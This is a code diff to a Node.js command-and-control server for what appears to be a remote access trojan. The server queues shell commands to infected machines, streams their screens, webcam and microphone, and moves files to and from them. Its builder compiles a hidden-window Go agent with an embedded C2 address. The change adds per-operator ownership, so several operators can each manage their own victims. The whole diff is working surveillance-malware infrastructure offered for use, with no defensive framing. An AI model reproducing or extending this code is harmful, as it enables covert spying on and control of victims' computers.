@@ -95,6 +95,9 @@ const safeName = (s) => String(s || '').replace(/[^\w.-]+/g, '_').slice(0, 40);
 const accentOf = (u) => (/^#[0-9a-f]{6}$/i.test(u?.accent || '') ? u.accent : '#8a8a8a');
 const snowOf = (u) => u?.snow !== false;
 
+const canSee = (u, c) => !!u && (u.role === 'admin' || (c.owner || '') === u.id);
+const ownClients = (u) => [...CLIENTS.values()].filter((c) => canSee(u, c));
+
 function view(c) {
   return {
     id: c.id, host: c.host, os: c.os, user: c.user, ip: c.ip, tag: c.tag,
@@ -198,6 +201,7 @@ const server = http.createServer(async (req, res) => {
     if (p === '/api/agent/register') {
       const b = await readBody(req);
       const id = String(b.id || '').slice(0, 64) || crypto.randomBytes(8).toString('hex');
+      const owner = String(b.owner || '').slice(0, 64);
       const c = CLIENTS.get(id) || {
         id, first: Date.now(), queue: [], out: new Map(), stream: false, scale: 2,
         subs: new Set(), frames: 0, fps: 0,
@@ -210,13 +214,15 @@ const server = http.createServer(async (req, res) => {
 
       for (const [oid, oc] of CLIENTS) {
         if (oid === id) continue;
-        if (oc.host === host && oc.user === user && oc.subs.size === 0 && oc.camSubs.size === 0) {
+        if (oc.host === host && oc.user === user && (oc.owner || '') === owner &&
+            oc.subs.size === 0 && oc.camSubs.size === 0) {
           CLIENTS.delete(oid);
         }
       }
 
       Object.assign(c, {
         host, user,
+        owner: owner || c.owner || '',
         os: String(b.os || '?').slice(0, 64),
         tag: String(b.tag || '').slice(0, 32),
         build: String(b.build || '').slice(0, 32),
@@ -353,30 +359,28 @@ const server = http.createServer(async (req, res) => {
 
   if (p === '/api/clients' && req.method === 'GET') {
     if (!user) return json(res, 401, { error: 'auth' });
-    return json(res, 200, [...CLIENTS.values()].map(view));
+    return json(res, 200, ownClients(user).map(view));
   }
 
   if (seg[0] === 'api' && seg[1] === 'clients' && seg[2]) {
     if (!user) return json(res, 401, { error: 'auth' });
     const c = CLIENTS.get(seg[2]);
+    if (!c || !canSee(user, c)) return json(res, 404, { error: 'клиент не найден' });
     const action = seg[3];
 
     if (action === 'cmd' && req.method === 'POST') {
-      if (!c) return json(res, 404, { error: 'клиент не найден' });
       const b = await readBody(req, MAX_BODY);
       const cid = queue(c.id, String(b.type || 'shell'), String(b.arg || ''), b.data);
       return json(res, 200, await waitOut(c, cid));
     }
 
     if (action === 'input' && req.method === 'POST') {
-      if (!c) return json(res, 404, { error: 'клиент не найден' });
       const b = await readBody(req);
       queue(c.id, 'input', JSON.stringify(b));
       return json(res, 200, { ok: true });
     }
 
     if (action === 'stream' && req.method === 'POST') {
-      if (!c) return json(res, 404, { error: 'клиент не найден' });
       const b = await readBody(req);
       c.stream = !!b.on;
       c.scale = 2;
@@ -385,7 +389,6 @@ const server = http.createServer(async (req, res) => {
     }
 
     if (action === 'mjpeg' && req.method === 'GET') {
-      if (!c) { res.writeHead(404); return res.end(); }
       c.stream = true;
       res.writeHead(200, {
         'Content-Type': 'multipart/x-mixed-replace; boundary=wr',
@@ -404,7 +407,6 @@ const server = http.createServer(async (req, res) => {
     }
 
     if (action === 'cam' && req.method === 'GET') {
-      if (!c) { res.writeHead(404); return res.end(); }
       res.writeHead(200, {
         'Content-Type': 'multipart/x-mixed-replace; boundary=wr',
         'Cache-Control': 'no-store, no-cache, must-revalidate',
@@ -422,7 +424,6 @@ const server = http.createServer(async (req, res) => {
     }
 
     if (action === 'audio' && req.method === 'GET') {
-      if (!c) return json(res, 404, {});
       const since = Number(url.searchParams.get('since')) || 0;
       const collect = () => c.audioChunks.filter((x) => x.seq > since).slice(0, 40).map((x) => x.b64);
       let chunks = collect();
@@ -437,12 +438,10 @@ const server = http.createServer(async (req, res) => {
     }
 
     if (action === 'stats' && req.method === 'GET') {
-      if (!c) return json(res, 404, { error: 'нет' });
       return json(res, 200, { fps: c.fps || 0, camFps: c.camFps || 0, stream: !!c.stream });
     }
 
     if (action === 'kill' && req.method === 'POST') {
-      if (!c) return json(res, 404, { error: 'нет' });
       for (const s of c.subs) { try { s.res.end(); } catch {} }
       for (const s of c.camSubs) { try { s.res.end(); } catch {} }
       CLIENTS.delete(c.id);
@@ -450,7 +449,6 @@ const server = http.createServer(async (req, res) => {
     }
 
     if (action === 'files' && req.method === 'GET') {
-      if (!c) return json(res, 404, { error: 'клиент не найден' });
       const cid = queue(c.id, 'ls', url.searchParams.get('path') || '');
       const out = await waitOut(c, cid);
       let list = [];
@@ -459,7 +457,6 @@ const server = http.createServer(async (req, res) => {
     }
 
     if (action === 'file' && req.method === 'GET') {
-      if (!c) return notFound(res);
       const target = url.searchParams.get('path') || '';
       const CH = 512 * 1024;
       let offset = 0;
@@ -492,7 +489,6 @@ const server = http.createServer(async (req, res) => {
     }
 
     if (action === 'file' && req.method === 'POST') {
-      if (!c) return json(res, 404, { error: 'клиент не найден' });
       const target = url.searchParams.get('path') || '';
       const raw = await readRaw(req);
       const cid = queue(c.id, 'up', target, raw.toString('base64'));
@@ -519,7 +515,7 @@ const server = http.createServer(async (req, res) => {
     try {
       fs.copyFileSync(path.join(ROOT, 'agent.go'), path.join(dir, 'agent.go'));
       fs.writeFileSync(path.join(dir, 'go.mod'), 'module agent\n\ngo 1.21\n');
-      const ld = `-s -w -H windowsgui -X main.c2=${c2} -X main.key=${KEY} -X main.tag=${tag} -X main.build=${name}`;
+      const ld = `-s -w -H windowsgui -X main.c2=${c2} -X main.key=${KEY} -X main.owner=${user.id} -X main.tag=${tag} -X main.build=${name}`;
       await exec(GO_BIN, ['build', '-trimpath', '-ldflags', ld, '-o', out, '.'], {
         cwd: dir, env: goEnv(), timeout: 300000, maxBuffer: 8 * 1024 * 1024
       });
@@ -548,7 +544,7 @@ const server = http.createServer(async (req, res) => {
 
   if (p === '/app' && req.method === 'GET') {
     if (!user) return redirect(res, '/login');
-    return html(res, 200, pages.appPage(user, [...CLIENTS.values()].map(view)));
+    return html(res, 200, pages.appPage(user, ownClients(user).map(view)));
   }
 
   if (p === '/app/builder' && req.method === 'GET') {
@@ -565,7 +561,7 @@ const server = http.createServer(async (req, res) => {
     if (!user) return redirect(res, '/login');
     const id = decodeURIComponent(p.slice('/app/client/'.length));
     const c = CLIENTS.get(id);
-    if (!c) return notFound(res);
+    if (!c || !canSee(user, c)) return notFound(res);
     const rawTab = url.searchParams.get('tab');
     const tab = ['rd', 'fm', 'sh', 'cam', 'mic'].includes(rawTab) ? rawTab : 'rd';
     return html(res, 200, pages.clientPage(user, view(c), tab));
